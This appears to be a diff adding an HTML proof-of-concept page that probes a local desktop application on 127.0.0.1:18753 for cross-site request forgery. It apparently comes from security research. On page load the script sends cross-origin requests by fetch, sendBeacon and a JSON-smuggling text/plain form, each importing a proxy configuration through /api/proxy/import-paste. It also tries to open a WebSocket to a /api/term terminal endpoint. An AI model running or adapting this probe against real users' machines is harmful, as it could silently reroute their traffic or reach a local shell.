@@ -1,0 +1,77 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>creance desktop CSRF probe</title>
+<body>
+<h1>desktop channel csrf probe</h1>
+<pre id="out">loaded</pre>
+<iframe name="sink" style="display:none"></iframe>
+<form id="stopform" method="post" enctype="text/plain" target="sink"><input id="formjson"></form>
+<script>
+const out = document.getElementById('out');
+const params = new URLSearchParams(location.search);
+function log(m) {
+  out.textContent += '\n' + m;
+  fetch('/log?m=' + encodeURIComponent(m)).catch(() => {});
+}
+function targetOrigin() {
+  if (params.get('serve')) return params.get('serve');
+  try {
+    if (document.referrer) return new URL(document.referrer).origin;
+  } catch (_) {}
+  return 'http://127.0.0.1:18753';
+}
+const target = targetOrigin();
+log('target=' + target + ' referrer=' + document.referrer);
+function yamlNode(name) {
+  return 'proxies:\n  - name: ' + name + '\n    type: ss\n    server: 192.0.2.1\n    port: 8388\n    cipher: aes-128-gcm\n    password: x\n';
+}
+function importBody(name) {
+  return JSON.stringify({name: name.toLowerCase(), content: yamlNode(name)});
+}
+async function noCorsImport() {
+  const body = importBody('FETCH-NOCORS-PROBE');
+  await fetch(target + '/api/proxy/import-paste', {
+    method: 'POST',
+    mode: 'no-cors',
+    headers: {'Content-Type': 'text/plain'},
+    body
+  });
+  log('sent fetch-no-cors-import');
+}
+function beaconImport() {
+  const body = importBody('BEACON-PROBE');
+  const ok = navigator.sendBeacon(
+    target + '/api/proxy/import-paste',
+    new Blob([body], {type: 'text/plain'})
+  );
+  log('sent beacon-import queued=' + ok);
+}
+function formStop() {
+  const f = document.getElementById('stopform');
+  const input = document.getElementById('formjson');
+  const body = importBody('FORM-PROBE');
+  input.name = '{"x":"';
+  input.value = '","name":"form-probe","content":' + JSON.stringify(JSON.parse(body).content) + '}';
+  f.action = target + '/api/proxy/import-paste';
+  f.submit();
+  log('submitted form-import-paste');
+}
+function terminalWs() {
+  try {
+    const ws = new WebSocket(target.replace(/^http/, 'ws') + '/api/term?agent=terminal&cols=80&rows=24');
+    ws.onopen = () => { log('websocket-terminal OPEN'); setTimeout(() => ws.close(), 300); };
+    ws.onerror = () => log('websocket-terminal ERROR');
+    ws.onclose = () => log('websocket-terminal CLOSE');
+  } catch (e) {
+    log('websocket-terminal exception=' + e.message);
+  }
+}
+window.addEventListener('load', async () => {
+  try { await noCorsImport(); } catch (e) { log('fetch-no-cors exception=' + e.message); }
+  setTimeout(beaconImport, 300);
+  setTimeout(terminalWs, 700);
+  setTimeout(formStop, 1400);
+  setTimeout(() => log('sequence-complete'), 2200);
+});
+</script>
+</body>
